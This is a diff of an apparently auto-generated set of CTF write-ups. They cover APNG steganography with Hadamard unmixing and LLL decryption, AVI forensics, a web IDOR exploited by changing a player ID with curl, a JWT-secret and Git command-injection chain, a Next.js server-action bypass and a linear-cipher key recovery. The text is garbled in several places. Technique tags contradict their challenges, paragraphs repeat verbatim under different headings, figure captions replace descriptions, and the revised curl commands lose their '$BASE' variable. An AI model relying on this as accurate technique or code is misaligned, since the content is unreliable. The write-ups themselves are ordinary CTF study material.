+## Triage & Core Vulnerability Summary
+`The Ladder Tax` is a multi-stage steganography, tomography, combinatorial optimization, and lattice-cryptanalysis challenge packaged inside a single 129-frame Animated PNG (APNG): 1. **Hadamard Exposure Unmixing (Frames 1–8):** Recover 8 binary planes hidden across 8 unordered `R = -B` exposure frames, revealing a plain-text specification banner and two SHA-256-verified JSON shards (`LDR0` and `LDR1`). 2.
 
-- Initial chat upload failure (significant diagnostic finding): Inspecting `media_1798366135131_287f30ea.jpg` showed standard IJG quality-85 quantization tables (`scale = 30`), only markers `SOI → DQT → SOF0 → DHT → SOS → EOI` with `0` trailing bytes, no magic signatures, and normal JPEG ringing in contrast-stretched/YCbCr/FFT views. Switching to the unmodified original file (`The_Ladder_Tax.png`) revealed the APNG container.
+- **Initial chat upload failure (significant diagnostic finding):** Inspecting `media_1798366135131_287f30ea.jpg` showed standard IJG quality-85 quantization tables (`scale = 30`), only markers `SOI → DQT → SOF0 → DHT → SOS → EOI` with `0` trailing bytes, no magic signatures, and normal JPEG ringing in contrast-stretched/YCbCr/FFT views. Switching to the unmodified original file (`The_Ladder_Tax.png`) revealed the APNG container.
 
-## Core Mechanism / Vulnerability / Math
-1. Orthogonal Hadamard Exposures (Frames 1–8): Differencing each frame `1..8` against Frame 0 crop `[300:476, 64:640]` showed exact `2×2`-uniform blocks with `G = 0`, `R = -B`, and `R ∈ {-8, -6, -4, -2, 0, 2, 4, 6, 8}` (so `R // 2 ∈ [-4, 4]`). All 8 frames had identical `R // 2` parity (`mod 2`). Testing all `128` sign vectors `w ∈ {±1}^8` (`w[0] = 1`) yielded exactly 8 orthogonal Hadamard vectors where `(stack w).sum(axis=0)` collapsed to the binary set `{-4, 4}`. - The vector `[1, 1, 1, 1, 1, -1, -1, -1]` rendered an `88×288` monochrome specification banner (`FIREFLY SURVEY / REGISTER 43`).
+**Core Mechanism:** 1. **Orthogonal Hadamard Exposures (Frames 1–8):** Differencing each frame `1..8` against Frame 0 crop `[300:476, 64:640]` showed exact `2×2`-uniform blocks with `G = 0`, `R = -B`, and `R ∈ {-8, -6, -4, -2, 0, 2, 4, 6, 8}` (so `R // 2 ∈ [-4, 4]`). All 8 frames had identical `R // 2` parity (`mod 2`). Testing all `128` sign vectors `w ∈ {±1}^8` (`w[0] = 1`) yielded exactly **8** orthogonal Hadamard vectors where `(stack * w).sum(axis=0)` collapsed to the binary set `{-4, 4}`.
 
-## Step-by-Step Execution
-1. Locate the intact APNG and parse chunk metadata: Copied `The_Ladder_Tax.png` into the workspace and parsed the PNG/APNG chunk sequence (`IHDR`, `acTL`, `fcTL`, `IDAT`, `fdAT`, `IEND`).
-2. Extract the 8 Hadamard planes and recover `spec.json`: Computed `diff = (frame - base)[::2, ::2, 0] // 2` for frames `1–8` sorted by delay `201..208`, checked all 128 sign vectors `w ∈ {±1}^8` (`w[0] = 1`), and extracted the 8 binary planes (`{-4, 4}`).
-3. Decode the filter log anchors and 120 rung projection frames: Decompressed `IDAT`/`fdAT` scanlines to extract the filter type byte of every scanline across Frame 0 and exposures `201..208`, decoded base-5 integers, and parsed the 120 `72×264` frames (`6×6` modules, polarity `R - B > 0`):
-4. Repair projections, match shuffled slopes, and reconstruct `M`: Repaired all 32 unanchored labels uniquely using exact total `58551`, saved `data.npz`, and ran Hungarian assignment + 2-opt swaps against the anchor residual: Solved the `250 × 168` linear least-squares system for the 4 missing slopes `[9, 17, 25, 36]` and...
-5. Solve the constrained shortest-path DP and decrypt the outer envelope: Compiled and executed `solve_dp.cpp` (`g++ -O3`): Recovered optimal route (`path.json`, length `65`): Independently verified all constraints and decrypted `spec['sealed']` using `key = SHA256(compact_path_json)` and HMAC-SHA256 CTR stream: The decrypted JSON...
-6. Recover `z` via LLL lattice reduction and decrypt the flag: Executed `solve_hnp.py` using a 27-dimensional Kannan embedding lattice (`m = 20`, `S_u = 2^25`, `K = 2^61`). Output from `task-105.log`:
+## Chronological Investigation & Execution
+### Step 1: Locate the intact APNG and parse chunk metadata
+Copied `The_Ladder_Tax.png` into the workspace and parsed the PNG/APNG chunk sequence (`IHDR`, `acTL`, `fcTL`, `IDAT`, `fdAT`, `IEND`). Key output: Delay frequency check for frames `9–128`: `40` unique labels in `1..44`, each appearing exactly `3` times, missing `[17, 21, 32, 37]`.
 
-## Scripts & Terminal Output Proof
-### `inspect_apng.py`
+*Script (`inspect_apng.py`):*
 ```python
 import struct
 import hashlib
@@ -13603,7 +13752,7 @@ print("Copies per label:", sorted(set(labels.values())))
 print("Missing labels:", sorted(set(range(1,45))-labels.keys()))
 ```
 
-### Terminal Output 1
+*Output (Step Output):*
 ```text
 IHDR: 960x960 bd=8 ct=2
    acTL: num_frames=129 num_plays=0
@@ -13616,19 +13765,81 @@ IHDR: 960x960 bd=8 ct=2
      frame 128: seq=255 72x264 @(64,128) delay=23/100 dop=0 bop=0
 ```
 
-### Terminal Output 2
+- Screenshot: Apng Container Inspection (`./evidence/the-ladder-tax/01-apng-container-inspection.png`)
+
+### Step 2: Extract the 8 Hadamard planes and recover `spec.json`
+Computed `diff = (frame - base)[::2, ::2, 0] // 2` for frames `1–8` sorted by delay `201..208`, checked all 128 sign vectors `w ∈ {±1}^8` (`w[0] = 1`), and extracted the 8 binary planes (`{-4, 4}`). - Plane 7 (`[1, 1, 1, 1, 1, -1, -1, -1]`) yielded the readable instruction image (`f18_combo1.png`).
+
+*Output (Step Output):*
 ```text
 FOUND LDR1 comb=(0, 3, 5, 6) inv=0 len=2141 sha256_ok=True
    FOUND LDR0 comb=(1, 2, 3, 4) inv=0 len=2141 sha256_ok=True
    Joined length: 4282
 ```
 
-## Evidence & Screenshots
-- Apng Container Inspection (`./evidence/the-ladder-tax/01-apng-container-inspection.png`)
-- Hadamard Exposure Recovery (`./evidence/the-ladder-tax/02-hadamard-exposure-recovery.png`)
-- Tomographic Reconstruction (`./evidence/the-ladder-tax/03-tomographic-reconstruction.png`)
-- Optimal Route Verification (`./evidence/the-ladder-tax/04-optimal-route-verification.png`)
-- Final Flag Verification (`./evidence/the-ladder-tax/05-final-flag-verification.png`)
+- Screenshot: Hadamard Exposure Recovery (`./evidence/the-ladder-tax/02-hadamard-exposure-recovery.png`)
+
+### Step 3: Decode the filter log anchors and 120 rung projection frames
+Decompressed `IDAT`/`fdAT` scanlines to extract the filter type byte of every scanline across Frame 0 and exposures `201..208`, decoded base-5 integers, and parsed the 120 `72×264` frames (`6×6` modules, polarity `R - B > 0`):
+
+*Output (Step Output):*
+```text
+Filter log length: 2368 Anchor count: 250
+   Parsed 250 anchors! First 5: [(10, 21, 43), (39, 18, 43), (20, 26, 62), (34, 32, 15), (14, 18, 52)]
+   frame 9 diff R/G/B uniq: [-3, 3] [0] [-3, 3]
+   frame 9 6x6 block std max: 0.0
+   Anchor labels check (polarity d>0):
+     lbl= 1: bad=0, total=58551
+     lbl= 2: bad=0, total=58551
+     lbl= 3: bad=0, total=58551
+     lbl= 4: bad=0, total=58551
+     lbl= 5: bad=0, total=58551
+     lbl= 6: bad=0, total=58551
+     lbl= 7: bad=0, total=58551
+     lbl=44: bad=0, total=58551
+```
+
+- Screenshot: Tomographic Reconstruction (`./evidence/the-ladder-tax/03-tomographic-reconstruction.png`)
+
+### Step 4: Repair projections, match shuffled slopes, and reconstruct `M`
+Repaired all 32 unanchored labels uniquely using exact total `58551`, saved `data.npz`, and ran Hungarian assignment + 2-opt swaps against the anchor residual: Solved the `250 × 168` linear least-squares system for the 4 missing slopes `[9, 17, 25, 36]` and reconstructed `M`: Saved the exact matrix to `grid.txt`.
+
+*Output (Step Output):*
+```text
+Uniquely repaired: 40/40, ambiguous: 0
+   Initial std(av-mu): 17.63474252718196 After subtracting 8 known slopes: 16.080920176335844 expected: 15.951224791959906
+   After subtracting Hungarian 32 slopes, residual std: 9.96867529248867 expected for TRUE match: 5.317074930653302
+   Initial err=24844.82
+   Iter 0: err=13859.87, std=7.413, missing=[9, 20, 25, 36]
+   Iter 1: err=8867.81, std=5.955, missing=[9, 17, 25, 42]
+   Iter 2: err=6633.52, std=5.150, missing=[9, 17, 25, 36]
+   Iter 3: err=6633.52, std=5.150, missing=[9, 17, 25, 36]
+```
+
+- Screenshot: Optimal Route Verification (`./evidence/the-ladder-tax/04-optimal-route-verification.png`)
+
+### Step 5: Solve the constrained shortest-path DP and decrypt the outer envelope
+Compiled and executed `solve_dp.cpp` (`g++ -O3`): Recovered optimal route (`path.json`, length `65`): Independently verified all constraints and decrypted `spec['sealed']` using `key = SHA256(compact_path_json)` and HMAC-SHA256 CTR stream: The decrypted JSON (`inner.json`) specified the HNP register over `p = 2^61 - 1` with 36 quantized...
+
+*Output (Step Output):*
+```text
+BEST primary=237 secondary=31603 best_d=1
+     d=0: 1022202248735 (238, 32287)
+     d=1: 1017907280755 (237, 31603)
+```
+
+- Screenshot: Final Flag Verification (`./evidence/the-ladder-tax/05-final-flag-verification.png`)
+
+### Step 6: Recover `z` via LLL lattice reduction and decrypt the flag
+Executed `solve_hnp.py` using a 27-dimensional Kannan embedding lattice (`m = 20`, `S_u = 2^25`, `K = 2^61`). Output from `task-105.log`:
+
+*Output (Step Output):*
+```text
+Trial 1: FOUND z=[35900510938410147, 1710646391533624967, 737954183725865737, 1497640478797869895, 938270050401056517, 2177549792023700243], good=34/36!
+   Outlier indices (1-based): [20, 27]
+   SHA256 match: True (ffed46d5df098cd3c67a12f312b05e5304870d9b7c8ff1210a6bc3e18e412444)
+   FLAG: BYPASS_CTF{gr4v17y_h45_n0_jur15d1c710n}
+```
 
 ## Verified Flag
 ```text
@@ -13636,7 +13847,7 @@ BYPASS_CTF{gr4v17y_h45_n0_jur15d1c710n}
 ```
 
 ## Takeaway
-Deterministic verification across all Steganography layers recovered The Ladder Tax.
+Deterministic verification across all Steganography stages recovered The Ladder Tax.
 
 ---
 
@@ -13649,20 +13860,24 @@ Deterministic verification across all Steganography layers recovered The Ladder 
 - **Techniques:** RSA, LSB / Stego, Heap / ROP Pwn
 
 ## Challenge Description
-> 
+> Inspecting D:\CTF\Downloads\The_Last_Exposure.zip locally confirms a single uncompressed/stored-frame AVI container (footage.avi, 124,440,296 bytes).
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Inspecting D:\CTF\Downloads\The_Last_Exposure.zip locally confirms a single uncompressed/stored-frame AVI container (footage.avi, 124,440,296 bytes). Parsing the RIFF AVI main header (avih) confirms 960 frames at 480×270 resolution (8-bit paletted grayscale pal8, ~129,600 bytes/frame × 960 ≈ 124.4 MB).
 
-## Core Mechanism / Vulnerability / Math
-Inspecting D:\CTF\Downloads\The_Last_Exposure.zip locally confirms a single uncompressed/stored-frame AVI container (footage.avi, 124,440,296 bytes). Parsing the RIFF AVI main header (avih) confirms 960 frames at 480×270 resolution (8-bit paletted grayscale pal8, ~129,600 bytes/frame × 960 ≈ 124.4 MB).
+**Core Mechanism:** Inspecting D:\CTF\Downloads\The_Last_Exposure.zip locally confirms a single uncompressed/stored-frame AVI container (footage.avi, 124,440,296 bytes). Parsing the RIFF AVI main header (avih) confirms 960 frames at 480×270 resolution (8-bit paletted grayscale pal8, ~129,600 bytes/frame × 960 ≈ 124.4 MB).
 
-## Step-by-Step Execution
-1. The Last Exposure: AVI Frame Forensics: DVR Recovery Headers, CAP-ID Exposure Grouping, ±4 Intensity Bitmap Extraction & SHA-256 Chain Traversal
-2. Executive Summary & Threat/Puzzle Model: The Last Exposure presents a 960-frame uncompressed grayscale DVR capture (footage.avi, 480×270 pal8). While casual playback shows routine surveillance footage with a camera HUD timestamp/capture ID, an audit trailer...
-3. Step-by-Step Technical Walkthrough: 4.1 DVR Recovery Headers (Frames 0–71) & Audit Trailer (Frames 912–959) Frames 0–71 contain the DVR recovery specification, and frames 912–959 contain the closing audit trailer.
+## Chronological Investigation & Execution
+### Step 1: The Last Exposure
+AVI Frame Forensics: DVR Recovery Headers, CAP-ID Exposure Grouping, ±4 Intensity Bitmap Extraction & SHA-256 Chain Traversal
+
+### Step 2: Executive Summary & Threat/Puzzle Model
+The Last Exposure presents a 960-frame uncompressed grayscale DVR capture (footage.avi, 480×270 pal8). While casual playback shows routine surveillance footage with a camera HUD timestamp/capture ID, an audit trailer and recovery headers embedded in the opening and closing...
+
+### Step 3: Step-by-Step Technical Walkthrough
+4.1 DVR Recovery Headers (Frames 0–71) & Audit Trailer (Frames 912–959) Frames 0–71 contain the DVR recovery specification, and frames 912–959 contain the closing audit trailer.
 
 ## Verified Flag
 ```text
@@ -13689,28 +13904,41 @@ Lossless Frame Sanitization: Re-encode raw/uncompressed surveillance exports wit
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Web/Build%20Games)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Build Games was an authenticated browser arcade with a player leaderboard, score submission and individual profile cards. The objective was to recover the flag from the private staff account. The vulnerability was Insecure Direct Object Reference (IDOR), a form of broken object-level access control in the player-profile route.
 
-The initial request to the homepage returned HTML containing a sign-in form with method `POST` and action `/login`, fields named `username` and `password`, and a registration link at `/register`. The `/robots.txt` request returned `404 Not Found`. The responses were consistent with an Express-style application, although the server framework and source code were not independently verified. After authentication, the dashboard showed user `priya` and exposed a link to `/player/8`. The leaderboard displayed ordinary player profile hyperlinks, whereas the staff account was marked private and had no hyperlink.
+The initial request to the homepage returned HTML containing a sign-in form with method `POST` and action `/login`, fields named `username` and `password`, and a registration link at `/register`. The `/robots.txt` request returned `404 Not Found`. The responses were consistent with an Express-style application, although the server framework and source code were not independently verified. After authentication, the dashboard showed user `priya` and exposed a link to `/player/8`.
 
-## Core Mechanism / Vulnerability / Math
-The profile route used a numeric player ID supplied directly in the URL. Hiding the staff player's hyperlink in the leaderboard did not prevent a client from requesting its profile directly. An authenticated demo session could retrieve the staff player object and its private vault by changing the requested object ID. The observed response demonstrates ineffective server-side object authorization on this route; the exact backend implementation is unknown.
+**Core Mechanism:** The profile route used a numeric player ID supplied directly in the URL. Hiding the staff player's hyperlink in the leaderboard did not prevent a client from requesting its profile directly. An authenticated demo session could retrieve the staff player object and its private vault by changing the requested object ID. The observed response demonstrates ineffective server-side object authorization on this route; the exact backend implementation is unknown.
 
-## Step-by-Step Execution
-1. Challenge Overview: Build Games was an authenticated browser arcade with a player leaderboard, score submission and individual profile cards. The objective was to recover the flag from the private staff account.
-2. Initial Observations: The initial request to the homepage returned HTML containing a sign-in form with method `POST` and action `/login`, fields named `username` and `password`, and a registration link at `/register`.
-3. Technical Analysis: The profile route used a numeric player ID supplied directly in the URL. Hiding the staff player's hyperlink in the leaderboard did not prevent a client from requesting its profile directly.
-4. Solution Walkthrough: 1. Inspect the public application The following initial requests were actually recorded: ~~~bash BASE="http://20.207.193.56:8081" curl -i "$BASE/" curl -i "$BASE/robots.txt" ~~~ Relevant response excerpts (omitting...
-5. Solution Script / Proof of Concept: The actual login and direct-profile `curl` commands are included in Steps 2 and 4. No standalone script was used; a separate replacement exploit is unnecessary.
-6. Result: Using the provided demo-session cookie, the staff profile was retrieved by changing the requested player ID to 1. The server returned HTTP 200 and the flag in the private vault, confirming the IDOR.
+## Chronological Investigation & Execution
+### Step 1: 1. Build Games
+**Points:** 100 **Author:** devjr
 
-## Evidence & Screenshots
-- Evidence Inventory (`./evidence/build-games/01-evidence-inventory.png`)
-- Initial Recon Login Form (`./evidence/build-games/02-initial-recon-login-form.png`)
-- Demo Login Redirect (`./evidence/build-games/03-demo-login-redirect.png`)
-- Leaderboard Staff Clue (`./evidence/build-games/04-leaderboard-staff-clue.png`)
-- Idor Player1 Final Flag (`./evidence/build-games/05-idor-player1-final-flag.png`)
+- Screenshot: Evidence Inventory (`./evidence/build-games/01-evidence-inventory.png`)
+
+### Step 2: Challenge Overview
+Build Games was an authenticated browser arcade with a player leaderboard, score submission and individual profile cards. The objective was to recover the flag from the private staff account.
+
+- Screenshot: Initial Recon Login Form (`./evidence/build-games/02-initial-recon-login-form.png`)
+
+### Step 3: Initial Observations
+The initial request to the homepage returned HTML containing a sign-in form with method `POST` and action `/login`, fields named `username` and `password`, and a registration link at `/register`. The `/robots.txt` request returned `404 Not Found`.
+
+- Screenshot: Demo Login Redirect (`./evidence/build-games/03-demo-login-redirect.png`)
+
+### Step 4: Technical Analysis
+The profile route used a numeric player ID supplied directly in the URL. Hiding the staff player's hyperlink in the leaderboard did not prevent a client from requesting its profile directly.
+
+- Screenshot: Leaderboard Staff Clue (`./evidence/build-games/04-leaderboard-staff-clue.png`)
+
+### Step 5: Solution Walkthrough
+**1. Inspect the public application** The following initial requests were actually recorded: ~~~bash BASE="http://20.207.193.56:8081" curl -i "BASE/" curl -i "BASE/robots.txt" ~~~ Relevant response excerpts (omitting styling and unrelated markup): ~~~http...
+
+- Screenshot: Idor Player1 Final Flag (`./evidence/build-games/05-idor-player1-final-flag.png`)
+
+### Step 6: Solution Script / Proof of Concept
+The actual login and direct-profile `curl` commands are included in Steps 2 and 4. No standalone script was used; a separate replacement exploit is unnecessary.
 
 ## Verified Flag
 ```text
@@ -13718,7 +13946,7 @@ BYPASS_CTF{1d0r_pl4y3r_l0ck3r_1d_sw4p}
 ```
 
 ## Takeaway
-Deterministic verification across all Web layers recovered Build Games.
+Deterministic verification across all Web stages recovered Build Games.
 
 ---
 
@@ -13735,24 +13963,35 @@ Deterministic verification across all Web layers recovered Build Games.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Web/InternalOps)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 
 
-## Core Mechanism / Vulnerability / Math
+**Core Mechanism:** The reported solution identified two related trust-boundary failures in the application: an insecure authentication configuration and unsafe processing of repository settings.
+
+## Chronological Investigation & Execution
+### Step 1: Approach
 The reported solution identified two related trust-boundary failures in the application: an insecure authentication configuration and unsafe processing of repository settings.
 
-## Step-by-Step Execution
-1. Approach: The reported solution identified two related trust-boundary failures in the application: an insecure authentication configuration and unsafe processing of repository settings.
-2. 1. Authentication weakness: The application reportedly used a predictable fallback JWT signing secret when a deployment-specific secret was not configured. This undermined the authenticity of the token claims.
-3. 2. Unsafe repository processing: The repository management feature reportedly incorporated configuration fields into shell-based Git operations without a safe argument boundary.
-4. 3. Result: The supplied solution records that command results were visible in the application's repository output and that the challenge flag was recovered. Flag: `BYPASS{315ab86e7c2e336503739613bb7adda1}`
-5. Security lessons: - Require a strong, unique signing secret and reject missing or insecure production configuration. - Validate administrative authorization using server-side identity and permission checks.
-6. Conclusion: The challenge illustrates that a failure in authentication can amplify a second failure in downstream command handling.
+- Screenshot: Challenge Evidence (`./evidence/internalops/01-challenge-evidence.png`)
 
-## Evidence & Screenshots
-- Challenge Evidence (`./evidence/internalops/01-challenge-evidence.png`)
-- Authentication Evidence (`./evidence/internalops/02-authentication-evidence.png`)
-- Flag Recovery (`./evidence/internalops/03-flag-recovery.png`)
+### Step 2: 1. Authentication weakness
+The application reportedly used a predictable fallback JWT signing secret when a deployment-specific secret was not configured. This undermined the authenticity of the token claims.
+
+- Screenshot: Authentication Evidence (`./evidence/internalops/02-authentication-evidence.png`)
+
+### Step 3: 2. Unsafe repository processing
+The repository management feature reportedly incorporated configuration fields into shell-based Git operations without a safe argument boundary.
+
+- Screenshot: Flag Recovery (`./evidence/internalops/03-flag-recovery.png`)
+
+### Step 4: 3. Result
+The supplied solution records that command results were visible in the application's repository output and that the challenge flag was recovered. **Flag:** `BYPASS{315ab86e7c2e336503739613bb7adda1}`
+
+### Step 5: Security lessons
+- Require a strong, unique signing secret and reject missing or insecure production configuration. - Validate administrative authorization using server-side identity and permission checks.
+
+### Step 6: Conclusion
+The challenge illustrates that a failure in authentication can amplify a second failure in downstream command handling. Both boundaries need independent safeguards so that compromising one does not automatically compromise the other.
 
 ## Verified Flag
 ```text
@@ -13773,22 +14012,26 @@ The challenge illustrates that a failure in authentication can amplify a second 
 - **Techniques:** ELF / Binary RE, SQLi / Web
 
 ## Challenge Description
-> 
+> Browsing NorthfallOps as a standard authenticated user grants access to /dashboard, where no admin controls are visible in the DOM. Inspecting loaded Next.js static chunks identifies the dashboard bundle: Evidence Retention Note: The live NorthfallOps web...
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Browsing NorthfallOps as a standard authenticated user grants access to /dashboard, where no admin controls are visible in the DOM. Inspecting loaded Next.js static chunks identifies the dashboard bundle:
 
 Evidence Retention Note: The live NorthfallOps web instance is offline and browser DevTools captures were not retained on disk, so live UI/network screenshots are intentionally omitted rather than fabricated. Figure 6.1 — Reconstructed Pipeline (Not a Live Capture)
 
-## Core Mechanism / Vulnerability / Math
-Browsing NorthfallOps as a standard authenticated user grants access to /dashboard, where no admin controls are visible in the DOM. Inspecting loaded Next.js static chunks identifies the dashboard bundle: Evidence Retention Note: The live NorthfallOps web instance is offline and browser DevTools captures were not retained on disk, so live UI/network screenshots are intentionally omitted rather than fabricated. Figure 6.1 — Reconstructed Pipeline (Not a Live Capture)
+**Core Mechanism:** Browsing NorthfallOps as a standard authenticated user grants access to /dashboard, where no admin controls are visible in the DOM. Inspecting loaded Next.js static chunks identifies the dashboard bundle: Evidence Retention Note: The live NorthfallOps web instance is offline and browser DevTools captures were not retained on disk, so live UI/network screenshots are intentionally omitted rather than fabricated. Figure 6.1 — Reconstructed Pipeline (Not a Live Capture)
 
-## Step-by-Step Execution
-1. Need To Know: Next.js Server Action Authorization Bypass: Client-Side Chunk Enumeration & Unprotected rotateMasterKey Invocation
-2. Executive Summary & Threat/Puzzle Model: Need To Know targets a Next.js App Router web application (NorthfallOps) where administrative functionality is enforced only in the client-side UI.
-3. Step-by-Step Technical Walkthrough: 4.1 Client-Side Role Gating vs. Exposed Server Action ID In Next.js App Router, Server Actions are invoked by sending a POST request to the route with a Next-Action HTTP header carrying the 40-hex-character action hash.
+## Chronological Investigation & Execution
+### Step 1: Need To Know
+Next.js Server Action Authorization Bypass: Client-Side Chunk Enumeration & Unprotected rotateMasterKey Invocation
+
+### Step 2: Executive Summary & Threat/Puzzle Model
+Need To Know targets a Next.js App Router web application (NorthfallOps) where administrative functionality is enforced only in the client-side UI.
+
+### Step 3: Step-by-Step Technical Walkthrough
+4.1 Client-Side Role Gating vs. Exposed Server Action ID In Next.js App Router, Server Actions are invoked by sending a POST request to the route with a Next-Action HTTP header carrying the 40-hex-character action hash.
 
 ## Verified Flag
 ```text
@@ -13809,21 +14052,27 @@ Enforce Server-Side AuthZ: Every Next.js Server Action is a public HTTP POST end
 - **Techniques:** SQLi / Web
 
 ## Challenge Description
-> 
+> Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): GF(2) Linearity Breakdown, KPA Key Cancellation & Gauss-Jordan Key Recovery. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): GF(2) Linearity Breakdown, KPA Key Cancellation & Gauss-Jordan Key Recovery. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Core Mechanism / Vulnerability / Math
-Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): GF(2) Linearity Breakdown, KPA Key Cancellation & Gauss-Jordan Key Recovery. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
+**Core Mechanism:** Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): GF(2) Linearity Breakdown, KPA Key Cancellation & Gauss-Jordan Key Recovery. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Step-by-Step Execution
-1. VANTAGE: Approach-First Algebraic Cryptanalysis: GF(2)-Linear S-Box Reduction, Known-Plaintext CTR Key Cancellation & Full 128-Bit Key Recovery via Gauss-Jordan Elimination
-2. Executive Summary: VANTAGE implements a custom 128-bit, 10-round SPN block cipher in CTR mode (cipher.py) and provides a captured nonce plus a 76-byte (4.75-block) ciphertext in output.txt.
-3. Known-Plaintext Keystream & Key Recovery Workflow: 4.1 Step 1 — Keystream Recovery via Known Header (0 Key Queries) The first 16 bytes of plaintext are known to be P0 = b'vantage-markets:'.
-4. Remediation Notes: Enforce Nonlinear Confusion: Replace GF(2)-linear byte transforms (_rotl8(gmul(x, c), k)) with a genuinely nonlinear S-box (such as finite-field inversion x^(-1) in GF(2^8) followed by an affine transform, as in AES) so...
+## Chronological Investigation & Execution
+### Step 1: VANTAGE
+Approach-First Algebraic Cryptanalysis: GF(2)-Linear S-Box Reduction, Known-Plaintext CTR Key Cancellation & Full 128-Bit Key Recovery via Gauss-Jordan Elimination
+
+### Step 2: Executive Summary
+VANTAGE implements a custom 128-bit, 10-round SPN block cipher in CTR mode (cipher.py) and provides a captured nonce plus a 76-byte (4.75-block) ciphertext in output.txt.
+
+### Step 3: Known-Plaintext Keystream & Key Recovery Workflow
+4.1 Step 1 — Keystream Recovery via Known Header (0 Key Queries) The first 16 bytes of plaintext are known to be P0 = b'vantage-markets:'. XORing P0 with the first 16-byte ciphertext block C0 directly yields the block-0 keystream KS0 = C0 ^ P0 = E_K(X0), where X0 = (nonce || 0).
+
+### Step 4: Remediation Notes
+Enforce Nonlinear Confusion: Replace GF(2)-linear byte transforms (_rotl8(gmul(x, c), k)) with a genuinely nonlinear S-box (such as finite-field inversion x^(-1) in GF(2^8) followed by an affine transform, as in AES) so rounds cannot collapse into A*X ^ B*K ^ C.
 
 ## Verified Flag
 ```text
